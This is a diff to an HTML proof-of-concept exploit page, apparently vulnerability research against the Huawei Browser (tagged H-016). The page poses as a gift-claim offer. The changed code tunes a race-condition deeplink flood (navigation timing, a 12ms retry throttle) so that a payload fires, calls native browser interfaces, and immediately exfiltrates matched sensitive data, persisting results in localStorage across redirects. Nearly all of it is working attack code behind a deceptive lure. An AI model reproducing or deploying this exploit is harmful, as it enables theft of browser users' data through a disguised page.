@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>华为浏览器专属礼遇 v3.9</title>
+<title>华为浏览器专属礼遇 v3.10</title>
 <style>
 body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f5}
 .btn{display:inline-block;padding:14px 40px;background:#c7000b;color:#fff;border-radius:24px;
@@ -16,34 +16,34 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 </style>
 </head>
 <body>
-<div id="ver">POC v3.9</div>
+<div id="ver">POC v3.10</div>
 <h3>华为浏览器专属礼遇已到账</h3>
 <p><button class="btn" id="get">立即领取</button></p>
-<div id="st">引擎待命（v3.9：导航1500ms落风暴期正中+梯次至5600吃满燃料窗）</div>
+<div id="st">引擎待命（v3.10：导航700ms先于风暴爬坡+RETRY节流12ms摊满预算）</div>
 <div id="tm">遥测：暂无数据（点击后此处实时显示fire/retry计数与nav时刻）</div>
 
 <script>
 'use strict';
 
 /* ================================================================
- * hub_feeds v3.9 = 遥测 + v3.9引擎配套
- *   v3.8十轮零WIN教训（遥测fires=15/retries=198/tnav=102）：
- *   风暴会把pending的victim导航饿住——导航越早饿得越久（v3.8饿到
- *   ~6s燃料耗尽后静默期=必败）；v3.7导航700ms时commit落2.98s=
- *   风暴期内→偶现WIN。v3.9：导航1500ms→commit≈3.8s落风暴期
- *   [990,~5900]正中+梯次至5600吃满手势门燃料窗。
+ * hub_feeds v3.10 = 遥测 + v3.10引擎配套
+ *   v3.9二十八轮零WIN+leveldb直读教训：fires=19全准点、retries=198
+ *   恒定=外部~200导航预算（全速17ms烧完到4.4s）、commit从未发生或
+ *   极晚（响应被风暴饿死）。v3.10：导航700ms（v3.7唯一实测成功
+ *   位形，请求先于风暴爬坡）+RETRY节流12ms把预算摊满[990,~5900]
+ *   燃料窗（24.8ms/针最优节奏）。
  *   WIN payload：invoke先于主弹框+juicy回调即时exfil
  *   （p3r+title+弹框）。本页400ms轮询p3eng实时显示。
  *   payload（WIN/RETRY）与race_feeds.html逐字节一致（改需同步）
  * ================================================================ */
 
-var RACE_URL = new URL('./race_feeds.html?v=39', location.href).href;
+var RACE_URL = new URL('./race_feeds.html?v=40', location.href).href;
 
 /* 胜出分支：PROBE3b —— 与race_feeds.html逐字节一致 */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.9' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.10' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -85,7 +85,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v3.9] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v3.10] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -128,31 +128,34 @@ function WIN_PAYLOAD() {
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
   /* 阶段5：主弹框（同步不可杀；期间invoke已在native侧处理） */
-  try { alert('[H-016 P3-WIN v3.9] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.10] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段6：1s结果弹框+p3r（跨redirect；juicy已即时exfil过则为兜底） */
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.9] ' + dump);
+      alert('[H-016 P3-RESULT v3.10] ' + dump);
     } catch (e) { }
   }, 1000);
 }
 
-/* 失败分支：遥测留痕+立即同步重发锚点deeplink（禁止导航！禁止频控！）
- * 与race_feeds.html逐字节一致。
- * 探针落地→若在race文档（commit前）→同步click重发→D后下一针：
- * 探针间隔≈D、跨commit窗口≈D → 必有一针跨越 = 必然WIN */
+/* 失败分支：遥测留痕+延迟12ms重发锚点deeplink（禁止导航！）
+ * 与race_feeds.html逐字节一致（改需同步）。
+ * v3.10节流：~200导航预算摊满燃料窗——D热~7-16ms+12ms延迟→
+ * 周期~20-28ms，swap落[990,~5900]窗内任意点皆有针覆盖
+ * （v3.9无延迟17ms全速烧完预算至4.4s，之后swap无覆盖=28轮零WIN） */
 function RETRY_PAYLOAD() {
   try {
     var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
     e.retries = (e.retries || 0) + 1;
     localStorage.setItem('p3eng', JSON.stringify(e));
   } catch (x0) { }
-  try {
-    var a = document.getElementById('go');
-    if (a) { a.click(); }
-  } catch (e) { }
+  setTimeout(function () {
+    try {
+      var a = document.getElementById('go');
+      if (a) { a.click(); }
+    } catch (e) { }
+  }, 12);
 }
 
 var st = document.getElementById('st');
@@ -182,7 +185,7 @@ document.getElementById('get').addEventListener('click', function () {
     try { w.location = RACE_URL; } catch (e) { w = window.open(RACE_URL, '_blank'); }
   }
   if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
-  st.textContent = 'v3.9引擎已武装：1500ms导航+梯次至5600，遥测面板实时刷新（下方）';
+  st.textContent = 'v3.10引擎已武装：700ms导航+节流循环至~5.9s，遥测面板实时刷新（下方）';
 });
 </script>
 </body>
